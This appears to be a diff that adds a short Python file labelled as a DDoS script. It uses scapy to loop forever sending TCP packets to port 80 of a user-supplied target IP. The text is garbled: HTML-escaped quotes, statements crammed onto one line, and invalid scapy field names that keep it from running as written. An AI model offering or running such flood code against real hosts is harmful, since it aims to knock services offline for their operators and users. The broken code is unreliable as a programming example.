@@ -1,0 +1,2 @@
+__code-examples__python__ddos_script__?
+from scapy.all import * source_IP = input(&quot;Enter IP address of Source: &quot;) target_IP = input(&quot;Enter IP address of Target: &quot;) source_port = int(input(&quot;Enter Source Port Number:&quot;)) i = 1  while True:    IP1 = IP(source_IP = source_IP, destination = target_IP)    TCP1 = TCP(srcport = source_port, dstport = 80)    pkt = IP1 / TCP1    send(pkt, inter = .001)        print (&quot;packet sent &quot;, i)       i = i + 1 #this is in python
